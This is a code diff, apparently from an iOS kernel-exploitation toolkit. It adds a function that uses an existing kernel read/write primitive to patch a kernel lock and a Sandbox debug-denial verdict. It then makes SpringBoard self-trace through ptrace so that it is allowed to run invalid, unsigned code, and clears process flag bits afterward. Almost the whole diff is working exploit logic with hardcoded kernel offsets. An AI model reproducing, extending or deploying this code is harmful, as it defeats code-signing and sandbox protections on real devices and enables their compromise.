@@ -3570,6 +3570,7 @@ typedef struct {
     uint64_t lockAddr;
     uint64_t msgAddr;
     uint64_t slide;
+    volatile int stop;
 } EPSBLockCtx;
 static EPSBLockCtx gEPSBLockCtx;
 static pthread_t gEPSBLockThread;
@@ -3588,7 +3589,8 @@ static void *EPSBLockHelper(void *arg) {
     unsigned attempts = 0;
     uint8_t *buf = malloc(0x4000);
     if (buf) {
-        for (int attempt = 0; attempt < 400 && !patched; ++attempt) {
+        for (int attempt = 0; attempt < 400 && !patched && !ctx->stop;
+             ++attempt) {
             attempts++;
             usleep(5000);
             uint64_t ksRaw = 0, kspRaw = 0;
@@ -3696,6 +3698,94 @@ static void *EPSBLockHelper(void *arg) {
             lw, cleared, back, patched]);
     }
     return NULL;
+}
+
+/* Remote self-trace from inside SpringBoard: SpringBoard's own thread calls
+ * ptrace(PT_TRACE_ME), so cs_allow_invalid(current proc == SpringBoard) uses
+ * SpringBoard's task->map directly. The only gate is the Sandbox system-debug
+ * denial evaluated with launchd's creds; we park it on the armed reporting
+ * lock and zero the verdict with EPSBLockHelper. */
+BOOL TCExecSpringBoardSelfTraceProbe(NSString **summary, NSError **error) {
+    TCKernel *kernel = TCKernel.shared;
+    if (!kernel.ready) {
+        if (error) *error = EPError(230, @"KRW is not ready");
+        return NO;
+    }
+    TCProcessInfo *sb = [TCProcess.shared processNamed:@"SpringBoard"];
+    if (!sb || !sb.procAddress) {
+        if (error) *error = EPError(231, @"SpringBoard not found");
+        return NO;
+    }
+    uint64_t sbProc = sb.procAddress;
+    uint32_t lflagOff = gEPLFlagOffset;
+    if (!lflagOff) lflagOff = 0x448;
+    uint64_t targetThread = krw_duo_general_target_thread();
+    if (!EPIsKernelPointer(targetThread)) {
+        if (error) *error = EPError(232, @"Duo target thread unavailable");
+        return NO;
+    }
+    uint32_t lfBefore = [kernel read32OrZero:sbProc + lflagOff];
+    uint64_t lockAddr = 0xfffffe000b855000ULL + kernel.kernelSlide;
+    uint64_t msgAddr = lockAddr + 0x20;
+    uint32_t lw = [kernel read32OrZero:lockAddr + 8];
+    uint32_t nw = lw | 0x00410000u;
+    uint64_t zero = 0;
+    (void)[kernel writeBuffer:msgAddr input:&zero size:8];
+    BOOL wrote = [kernel writeBuffer:lockAddr + 8 input:&nw size:4];
+    uint32_t back = [kernel read32OrZero:lockAddr + 8];
+    TCTweakCoreWatcherLog([NSString stringWithFormat:
+        @"EPSBTRACE lock addr=0x%llx msg=0x%llx lw=0x%x nw=0x%x "
+        @"wrote=%d back=0x%x thread=0x%llx sbProc=0x%llx lflag=0x%x",
+        (unsigned long long)lockAddr, (unsigned long long)msgAddr, lw, nw,
+        wrote, back, (unsigned long long)targetThread,
+        (unsigned long long)sbProc, lfBefore]);
+    if (wrote && back == nw) {
+        gEPSBLockCtx.targetThread = targetThread;
+        gEPSBLockCtx.lockAddr = lockAddr;
+        gEPSBLockCtx.msgAddr = msgAddr;
+        gEPSBLockCtx.slide = kernel.kernelSlide;
+        gEPSBLockCtx.stop = 0;
+        int pr = pthread_create(&gEPSBLockThread, NULL, EPSBLockHelper,
+                                &gEPSBLockCtx);
+        gEPSBLockThreadStarted = (pr == 0);
+        TCTweakCoreWatcherLog([NSString stringWithFormat:
+            @"EPSBTRACE helper pthread_create=%d", pr]);
+    }
+    uint64_t ptraceArgs[8] = {0, 0, 0, 0, 0, 0, 0, 0};
+    uint64_t ptraceRet = ~0ULL;
+    NSError *ptraceErr = nil;
+    BOOL callOK = krw_duo_general_call_name("ptrace", ptraceArgs,
+                                            &ptraceRet, &ptraceErr);
+    gEPSBLockCtx.stop = 1;
+    if (gEPSBLockThreadStarted) {
+        pthread_join(gEPSBLockThread, NULL);
+        gEPSBLockThreadStarted = NO;
+    }
+    uint64_t allows = 0;
+    BOOL allowsOK = EPReadProcTXMAllows(kernel, sbProc, &allows);
+    uint32_t lfAfter = [kernel read32OrZero:sbProc + lflagOff];
+    uint32_t lfClear = lfAfter & ~(0x2000u | 0x400u | 0x800u);
+    if (lfClear != lfAfter)
+        (void)[kernel writeBuffer:sbProc + lflagOff input:&lfClear size:4];
+    uint32_t lfFinal = [kernel read32OrZero:sbProc + lflagOff];
+    TCTweakCoreWatcherLog([NSString stringWithFormat:
+        @"EPSBTRACE result callOK=%d ret=0x%llx err=%@ allowsOK=%d "
+        @"allows=0x%llx bit0=%llu lflag 0x%x->0x%x->0x%x",
+        callOK, (unsigned long long)ptraceRet,
+        ptraceErr.localizedDescription ?: @"none", allowsOK,
+        (unsigned long long)allows, (unsigned long long)(allows & 1),
+        lfBefore, lfAfter, lfFinal]);
+    if (!allowsOK || (allows & 1) == 0) {
+        if (error) *error = EPError(233, [NSString stringWithFormat:
+            @"SpringBoard allowsInvalidCode not set (callOK=%d ret=0x%llx "
+            @"allows=0x%llx)", callOK, (unsigned long long)ptraceRet,
+            (unsigned long long)allows]);
+        return NO;
+    }
+    if (summary) *summary = [NSString stringWithFormat:
+        @"sbSelfTrace ret=0x%llx allows=0x%llx",
+        (unsigned long long)ptraceRet, (unsigned long long)allows];
+    return YES;
 }
 
 /* Cross-process user-memory read probe: walk the target task's vm_map and
